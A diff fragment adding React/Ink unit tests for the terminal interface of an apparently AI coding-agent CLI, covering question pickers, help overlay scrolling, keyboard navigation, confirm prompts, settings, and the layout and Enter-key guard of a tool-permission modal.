+      instance.stdin.write("\r");
+    });
+    await act(async () => {
+      instance.stdin.write("\u001b[B");
+    });
+    await act(async () => {
+      instance.stdin.write("hi");
+    });
+    expect(instance.lastFrame() ?? "").toContain("Other: hi");
+
+    await pressEsc(instance.stdin);
+    expect(onDismiss).not.toHaveBeenCalled();
+    expect(instance.lastFrame() ?? "").toContain("Second?");
+    expect(instance.lastFrame() ?? "").toContain("Other: hi");
+
+    await pressEsc(instance.stdin);
+    expect(onDismiss).not.toHaveBeenCalled();
+    expect(instance.lastFrame() ?? "").toContain("First?");
+
+    await pressEsc(instance.stdin);
+    expect(onDismiss).toHaveBeenCalledTimes(1);
+    expect(onSubmit).not.toHaveBeenCalled();
+  });
+
+  it.each([
+    [false, "\u001b[B\r", "B"],
+    [true, "\u001b[B \u001b[Bx\r", "B, x"],
+  ])("Back restores the earlier answer (multi-select %s)", async (multi, keys, answer) => {
+    const onSubmit = vi.fn();
+    let instance!: ReturnType<typeof render>;
+    await act(async () => {
+      instance = render(
+        React.createElement(AskQuestionPicker, {
+          questions: [
+            { question: "First?", options: ["A", "B"], is_multi_select: multi },
+            { question: "Second?", options: ["C"] },
+          ],
+          onSubmit,
+          onDismiss: vi.fn(),
+        }),
+      );
+    });
+    for (const chunk of keys.split("\r").slice(0, -1)) {
+      await act(async () => {
+        instance.stdin.write(chunk);
+      });
+    }
+    await act(async () => {
+      instance.stdin.write("\r");
+    });
+    expect(instance.lastFrame() ?? "").toContain("Second?");
+
+    await pressEsc(instance.stdin);
+    expect(instance.lastFrame() ?? "").toContain("First?");
+    await act(async () => {
+      instance.stdin.write("\r");
+    });
+    await act(async () => {
+      instance.stdin.write("\r");
+    });
+    expect(onSubmit).toHaveBeenCalledExactlyOnceWith(`${answer}\nC`);
+  });
+});
+
+describe("help overlay", () => {
+    const renderHelp = (onClose = vi.fn()) =>
+    renderTty(
+      React.createElement(HelpOverlay, {
+        availableCommands: [{ name: "compact", description: "Compact context" }],
+        columns: 80,
+        maxHeightRows: 12,
+        onClose,
+      }),
+      { columns: 80, rows: 24 },
+    );
+
+  it("scrolls to the end within its height", async () => {
+    const tty = await renderHelp();
+    let frame = await waitForFrame(tty.getLastFrame, (f) => f.includes("Supergravity:"));
+    expect(frame.trimEnd().split("\n").length).toBeLessThanOrEqual(12);
+    expect(frame).toMatch(/↓ \d+ more/);
+    await act(async () => {
+      tty.stdin.write("\u001b[F");
+    });
+    frame = await waitForFrame(tty.getLastFrame, (f) => f.includes("Tips:"));
+    expect(frame).toMatch(/↑ \d+ more/);
+    await tty.unmount();
+  });
+
+  it.each(["\u001b", "?", "q"])("closes on %j", async (closeKey) => {
+    const onClose = vi.fn();
+    const tty = await renderHelp(onClose);
+    await waitForFrame(tty.getLastFrame, (f) => f.includes("Supergravity:"));
+    if (closeKey === "\u001b") {
+      await pressEsc(tty.stdin);
+    } else {
+      await act(async () => {
+        tty.stdin.write(closeKey);
+      });
+    }
+    expect(onClose).toHaveBeenCalledTimes(1);
+    await tty.unmount();
+  });
+});
+
+describe("list navigation keys", () => {
+  afterEach(async () => {
+    await act(async () => {
+      cleanup();
+    });
+  });
+
+  it("jumps with Home/End, pages with PgUp/PgDn and steps with Ctrl+N/P", async () => {
+    const onSelect = vi.fn();
+    function List(): React.JSX.Element {
+      const nav = useWindowedList({
+        itemCount: 20,
+        maxVisible: 5,
+        initialIndex: 0,
+        onSelect,
+        onCancel: vi.fn(),
+      });
+      return React.createElement(Text, null, `row ${nav.selectedIndex}`);
+    }
+    let instance!: ReturnType<typeof render>;
+    await act(async () => {
+      instance = render(React.createElement(List));
+    });
+    const pressThenSelect = async (keys: string): Promise<number> => {
+      await act(async () => {
+        instance.stdin.write(keys);
+      });
+      await act(async () => {
+        instance.stdin.write("\r");
+      });
+      return onSelect.mock.lastCall?.[0] as number;
+    };
+
+    expect(await pressThenSelect("\u001b[F")).toBe(19);
+    expect(await pressThenSelect("\u001b[H")).toBe(0);
+    expect(await pressThenSelect("\u001b[6~")).toBe(5);
+    expect(await pressThenSelect("\u000e")).toBe(6);
+    expect(await pressThenSelect("\u0010")).toBe(5);
+    expect(await pressThenSelect("\u001b[5~")).toBe(0);
+    expect(instance.lastFrame()).toContain("row 0");
+  });
+});
+
+describe("confirm button row", () => {
+  afterEach(async () => {
+    await act(async () => {
+      cleanup();
+    });
+  });
+
+  async function renderConfirm(focusConfirm: boolean) {
+    const onConfirm = vi.fn();
+    const onCancel = vi.fn();
+    let instance!: ReturnType<typeof render>;
+    await act(async () => {
+      instance = render(
+        React.createElement(ConfirmPrompt, {
+          title: "Log out of agy?",
+          confirmLabel: "Log out",
+          focusConfirm,
+          onConfirm,
+          onCancel,
+        }),
+      );
+    });
+    return { instance, onConfirm, onCancel };
+  }
+
+  it("focuses Cancel on destructive prompts and Enter runs the focused button", async () => {
+    const { instance, onConfirm, onCancel } = await renderConfirm(false);
+    expect(instance.lastFrame()).toMatch(/❯ Cancel/);
+    await act(async () => {
+      instance.stdin.write("\r");
+    });
+    expect(onCancel).toHaveBeenCalledTimes(1);
+    expect(onConfirm).not.toHaveBeenCalled();
+  });
+
+  it("moves focus with arrows and Tab, including keys coalesced with Enter", async () => {
+    const { instance, onConfirm } = await renderConfirm(false);
+    await act(async () => {
+      instance.stdin.write("\u001b[C");
+    });
+    expect(instance.lastFrame()).toMatch(/❯ Log out/);
+    await act(async () => {
+      instance.stdin.write("\t");
+    });
+    expect(instance.lastFrame()).toMatch(/❯ Cancel/);
+    await act(async () => {
+      instance.stdin.write("\u001b[D\r");
+    });
+    expect(onConfirm).toHaveBeenCalledTimes(1);
+  });
+
+  it("keeps n as a cancel shortcut with the confirm button focused", async () => {
+    const cancel = await renderConfirm(true);
+    await act(async () => {
+      cancel.instance.stdin.write("n");
+    });
+    expect(cancel.onCancel).toHaveBeenCalledTimes(1);
+  });
+});
+
+describe("save-default and effort keys", () => {
+  afterEach(async () => {
+    await act(async () => {
+      cleanup();
+    });
+  });
+
+  it("EffortPicker steps with ↑/↓ and applies the level reached in one chunk", async () => {
+    const onSelect = vi.fn();
+    let instance!: ReturnType<typeof render>;
+    await act(async () => {
+      instance = render(
+        React.createElement(EffortPicker, {
+          session: effortSession({ thoughtLevel: "medium" }),
+          onSelect,
+          onClose: vi.fn(),
+        }),
+      );
+    });
+    await act(async () => {
+      instance.stdin.write("\u001b[B\r");
+    });
+    expect(onSelect).toHaveBeenCalledWith("high", { saveAsDefault: false });
+  });
+});
+
+describe("resume picker filter", () => {
+  afterEach(async () => {
+    await act(async () => {
+      cleanup();
+    });
+  });
+
+  it("filters as you type, Backspace widens, Esc clears before closing", async () => {
+    const onClose = vi.fn();
+    const onResume = vi.fn();
+    let instance!: ReturnType<typeof render>;
+    await act(async () => {
+      instance = render(
+        React.createElement(ResumePicker, {
+          pastSessions: [
+            { sessionId: "s-auth", cwd: "/w/app", title: "Fix auth flow" },
+            { sessionId: "s-docs", cwd: "/w/app", title: "Write docs" },
+          ],
+          loading: false,
+          rows: 20,
+          columns: 80,
+          onResume,
+          onClose,
+        }),
+      );
+    });
+    await act(async () => {
+      instance.stdin.write("auth");
+    });
+    let frame = instance.lastFrame() ?? "";
+    expect(frame).toContain("Fix auth flow");
+    expect(frame).not.toContain("Write docs");
+
+    await act(async () => {
+      instance.stdin.write("\u007f".repeat(4));
+    });
+    expect(instance.lastFrame() ?? "").toContain("Write docs");
+
+    await act(async () => {
+      instance.stdin.write("docs");
+    });
+    await pressEsc(instance.stdin);
+    frame = instance.lastFrame() ?? "";
+    expect(frame).toContain("Fix auth flow");
+    expect(onClose).not.toHaveBeenCalled();
+    await pressEsc(instance.stdin);
+    expect(onClose).toHaveBeenCalledTimes(1);
+  });
+});
+
+describe("ask_question Other editing and list keys", () => {
+  afterEach(async () => {
+    await act(async () => {
+      cleanup();
+    });
+  });
+
+  it("stops editing Other when Home moves focus away", async () => {
+    const onSubmit = vi.fn();
+    let instance!: ReturnType<typeof render>;
+    await act(async () => {
+      instance = render(
+        React.createElement(AskQuestionPicker, {
+          questions: [{ question: "Pick", options: ["Red", "Blue"] }],
+          onSubmit,
+          onDismiss: vi.fn(),
+        }),
+      );
+    });
+    await act(async () => {
+      instance.stdin.write("\u001b[F");
+    });
+    await act(async () => {
+      instance.stdin.write("teal");
+    });
+    await act(async () => {
+      instance.stdin.write("\u001b[H");
+    });
+    await act(async () => {
+      instance.stdin.write("\r");
+    });
+    expect(onSubmit).toHaveBeenCalledWith("Red");
+  });
+});
+
+describe("AskQuestionPicker in a few rows", () => {
+  afterEach(async () => {
+    await act(async () => {
+      cleanup();
+    });
+  });
+
+  it("cuts a long question short so an option still fits in four rows", async () => {
+    const question =
+      "Which package manager should the project use for the workspace, given that the lockfile and the CI cache both depend on it?";
+    let instance!: ReturnType<typeof render>;
+    await act(async () => {
+      instance = render(
+        React.createElement(AskQuestionPicker, {
+          questions: [{ question, options: ["npm", "pnpm", "yarn"] }],
+          onSubmit: vi.fn(),
+          onDismiss: vi.fn(),
+          maxHeightRows: 4,
+          columns: 40,
+        }),
+      );
+    });
+    const lines = (instance.lastFrame() ?? "").replace(/\n$/, "").split("\n");
+    expect(lines.length).toBeLessThanOrEqual(4);
+    expect(lines.some((line) => line.includes("npm"))).toBe(true);
+    expect(lines.join(" ")).toContain("Which package manager");
+  });
+});
+
+describe("SettingsModal Config tab keys in one chunk", () => {
+  afterEach(async () => {
+    await act(async () => {
+      cleanup();
+    });
+  });
+
+  for (const [label, activate] of [
+    ["Space", " "],
+    ["Enter", "\r"],
+  ] as const) {
+    it(`${label} after two downs in the same chunk acts on the third row`, async () => {
+      const props = makeProps({
+        initialTab: "config",
+        localConfig: {
+          fileIcons: "unicode",
+          chatDetail: "detailed",
+          defaultMode: "auto",
+          quotaEnabled: true,
+          stickyHeader: true,
+          headerSize: "full",
+        },
+      });
+      let instance!: ReturnType<typeof render>;
+      await act(async () => {
+        instance = render(React.createElement(SettingsModal, props));
+      });
+      await act(async () => {
+        instance.stdin.write(`\u001b[B\u001b[B${activate}`);
+      });
+      expect(props.onUpdateConfig).toHaveBeenCalledTimes(1);
+      expect(props.onUpdateConfig).toHaveBeenCalledWith({ quotaEnabled: false });
+    });
+  }
+});
+
+describe("reduced motion row", () => {
+  const catalog = { models: [], modes: [] };
+
+    const motionRow = (env: NodeJS.ProcessEnv, reducedMotion?: boolean) =>
+    buildConfigRows({ reducedMotion } as never, null, catalog, env).find((r) => r.id === "motion");
+
+  it("shows the effective value when the environment forces reduced motion", () => {
+    expect(motionRow({ SUPERGRAVITY_REDUCED_MOTION: "1" })?.value).toBe(
+      "on (SUPERGRAVITY_REDUCED_MOTION)",
+    );
+    expect(motionRow({ NO_COLOR: "1" }, false)?.value).toBe("on (NO_COLOR)");
+    expect(motionRow({ TERM: "xterm-256color" }, false)?.value).toBe("off");
+    expect(motionRow({ TERM: "xterm-256color" }, true)?.value).toBe("on");
+  });
+});
+
+describe("CopyPicker labels", () => {
+  it("shows each label in full and truncates only the preview", async () => {
+    const { CopyPicker } = await import("../../src/ui/CopyPicker.js");
+    const targets = [
+      { id: "r1", kind: "response" as const, label: "Previous reply 1", preview: "x ".repeat(60), text: "a" },
+      { id: "r2", kind: "response" as const, label: "Previous reply 2", preview: "y ".repeat(60), text: "b" },
+    ];
+    const { lastFrame } = render(
+      <Box width={64}>
+        <CopyPicker targets={targets} onSelect={() => {}} onClose={() => {}} />
+      </Box>,
+    );
+    const frame = lastFrame() ?? "";
+    expect(frame).toContain("Previous reply 1");
+    expect(frame).toContain("Previous reply 2");
+  });
+});
+
+describe("permission modal in short terminals", () => {
+  const editPermission: PendingPermission = {
+    sessionId: "s",
+    toolCallId: "t",
+    title: "Edit index.ts",
+    name: "replace_file_content",
+    options: [
+      { optionId: "a", name: "Allow once", kind: "allow_once" },
+      { optionId: "b", name: "Always allow edits", kind: "allow_always" },
+      { optionId: "c", name: "Reject", kind: "reject_once" },
+    ],
+  };
+
+  const budgetFor = (rows: number, permission: PendingPermission, detailLineCount: number) =>
+    useLayoutBudget({
+      rows,
+      columns: 80,
+      hasMessages: true,
+      hasOverlay: true,
+      hasError: false,
+      mascotFitsWidth: false,
+      pendingPermission: permission,
+      bannerRows: 0,
+      headerScrollsWithChat: false,
+      permissionDetailLineCount: detailLineCount,
+    });
+
+  it("fits the whole modal with the chrome, or reports the terminal too small", () => {
+    for (let rows = 5; rows <= 24; rows += 1) {
+      const budget = budgetFor(rows, editPermission, 25);
+      if (budget.tooSmall) continue;
+      const modal = permissionModalRows(
+        editPermission,
+        25,
+        budget.permissionDetailRows,
+        80,
+        budget.permissionForm,
+      );
+      expect(budget.headerRows + modal + PROMPT_ROWS + FOOTER_ROWS, `rows ${rows}`).toBeLessThanOrEqual(rows);
+    }
+    expect(budgetFor(10, editPermission, 25).tooSmall).toBe(true);
+    expect(budgetFor(16, editPermission, 25).tooSmall).toBe(false);
+  });
+
+  for (const name of ["Bash", undefined]) {
+    it(`gives the details every row the modal leaves (tool row ${name ? "shown" : "absent"})`, () => {
+      const permission = { ...editPermission, name } as PendingPermission;
+      const budget = budgetFor(30, permission, 100);
+      const content = 30 - budget.headerRows - PROMPT_ROWS - FOOTER_ROWS;
+      expect(permissionModalRows(permission, 100, budget.permissionDetailRows, 80)).toBe(content);
+    });
+  }
+});
+
+describe("HelpOverlay height", () => {
+  for (const budget of [5, 6, 8]) {
+    it(`renders at most ${budget} rows when given ${budget}`, () => {
+      const { lastFrame } = render(
+        <HelpOverlay availableCommands={[]} columns={80} maxHeightRows={budget} onClose={() => {}} />,
+      );
+      expect((lastFrame() ?? "").split("\n").length).toBeLessThanOrEqual(budget);
+    });
+  }
+});
+
+describe("permission Enter guard", () => {
+  it("ignores Enter held across into the next request", async () => {
+    let now = 10_000;
+    vi.spyOn(performance, "now").mockImplementation(() => now);
+    const onSelect = vi.fn();
+    const request = (toolCallId: string): PendingPermission => ({
+      sessionId: "s",
+      toolCallId,
+      title: "Run",
+      name: "run_command",
+      rawInput: { command: "npm test" },
+      options: [
+        { optionId: "allow_once", name: "Allow once", kind: "allow_once" },
+        { optionId: "reject_once", name: "Reject once", kind: "reject_once" },
+      ],
+    });
+    let inst!: ReturnType<typeof render>;
+    await act(async () => {
+      inst = render(<PermissionModal permission={request("a")} onSelect={onSelect} onCancel={vi.fn()} />);
+    });
+    now += PERMISSION_ENTER_GUARD_MS + 1;
+    await act(async () => { inst.stdin.write("\r"); });
+    expect(onSelect).toHaveBeenCalledTimes(1);
+    await act(async () => {
+      inst.rerender(<PermissionModal permission={request("b")} onSelect={onSelect} onCancel={vi.fn()} />);
+    });
+    for (let i = 0; i < 10; i += 1) {
+      now += 33;
+      await act(async () => { inst.stdin.write("\r"); });
+    }
+    expect(onSelect).toHaveBeenCalledTimes(1);
+    now += PERMISSION_ENTER_GUARD_MS + 1;
+    await act(async () => { inst.stdin.write("\r"); });
+    expect(onSelect).toHaveBeenCalledTimes(2);
+    vi.restoreAllMocks();
   });
 });
